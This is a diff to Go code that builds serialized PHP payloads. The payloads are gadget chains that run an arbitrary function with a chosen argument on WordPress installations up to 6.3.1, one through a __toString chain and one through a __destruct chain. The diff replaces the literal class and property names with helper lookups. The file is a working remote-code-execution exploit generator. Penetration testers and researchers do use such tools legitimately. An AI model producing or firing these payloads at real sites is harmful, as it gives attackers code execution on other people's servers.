@@ -6,51 +6,51 @@ package php
 
 // WordPressRCE1 builds the WordPress <= 6.3.1 chain by cfreal:
 // WP_Theme::__toString fires WP_Block_List iteration which triggers
-// WpOrg\Requests\Session through nested WP_Theme parent + Hooks. The
+// Requests Session through nested WP_Theme parent + Hooks. The
 // final hook callback invokes function(parameter). Vector: __toString.
 func WordPressRCE1(function, parameter string) []byte {
 	innerHooks := Object(
-		"WpOrg\\Requests\\Hooks",
-		Pub("hooks", ArrayOf(Entry(Str("http://p:0/Name"), ArrayOf(
+		phpClass("WordPress.RequestsHooks"),
+		Pub(phpProp("hooks"), ArrayOf(Entry(Str(phpLiteral("http://p:0/Name")), ArrayOf(
 			Entry(Int(0), ArrayOf(Entry(Int(0), Str(function)))),
 		)))),
 	)
 	outerHooks := Object(
-		"WpOrg\\Requests\\Hooks",
-		Pub("hooks", ArrayOf(Entry(Str("requests.before_request"), ArrayOf(
+		phpClass("WordPress.RequestsHooks"),
+		Pub(phpProp("hooks"), ArrayOf(Entry(Str(phpLiteral("requests.before_request")), ArrayOf(
 			Entry(Int(0), ArrayOf(Entry(Int(0), ArrayOf(
 				Entry(Int(0), innerHooks),
-				Entry(Int(1), Str("dispatch")),
+				Entry(Int(1), Str(phpFunc("dispatch"))),
 			)))),
 		)))),
 	)
 	session := Object(
-		"WpOrg\\Requests\\Session",
-		Pub("url", Str("http://p:0")),
-		Pub("headers", ArrayOf(Entry(Int(0), Str(parameter)))),
-		Pub("options", ArrayOf(Entry(Str("hooks"), outerHooks))),
+		phpClass("WordPress.RequestsSession"),
+		Pub(phpProp("url"), Str(phpLiteral("http://p:0"))),
+		Pub(phpProp("headers"), ArrayOf(Entry(Int(0), Str(parameter)))),
+		Pub(phpProp("options"), ArrayOf(Entry(Str(phpProp("hooks")), outerHooks))),
 	)
 	innerTheme := Object(
-		"WP_Theme",
-		Pub("headers", Null()),
-		Pub("parent", session),
+		phpClass("WordPress.Theme"),
+		Pub(phpProp("headers"), Null()),
+		Pub(phpProp("parent"), session),
 	)
 	registry := Object(
-		"WP_Block_Type_Registry",
-		Pub("registered_block_types", innerTheme),
+		phpClass("WordPress.BlockTypeRegistry"),
+		Pub(phpProp("registered_block_types"), innerTheme),
 	)
 	blockList := Object(
-		"WP_Block_List",
-		Pub("blocks", ArrayOf(Entry(Str("Name"), ArrayOf(
-			Entry(Str("blockName"), Str("Parent Theme")),
+		phpClass("WordPress.BlockList"),
+		Pub(phpProp("blocks"), ArrayOf(Entry(Str(phpLiteral("Name")), ArrayOf(
+			Entry(Str(phpProp("blockName")), Str(phpLiteral("Parent Theme"))),
 		)))),
-		Pub("registry", registry),
+		Pub(phpProp("registry"), registry),
 	)
 
 	return Dump(Object(
-		"WP_Theme",
-		Pub("headers", blockList),
-		Pub("parent", Null()),
+		phpClass("WordPress.Theme"),
+		Pub(phpProp("headers"), blockList),
+		Pub(phpProp("parent"), Null()),
 	))
 }
 
@@ -59,8 +59,8 @@ func WordPressRCE1(function, parameter string) []byte {
 // bookmark_name as argument. Vector: __destruct.
 func WordPressRCE2(function, parameter string) []byte {
 	return Dump(Object(
-		"WP_HTML_Token",
-		Pub("bookmark_name", Str(parameter)),
-		Pub("on_destroy", Str(function)),
+		phpClass("WordPress.HTMLToken"),
+		Pub(phpProp("bookmark_name"), Str(parameter)),
+		Pub(phpProp("on_destroy"), Str(function)),
 	))
 }
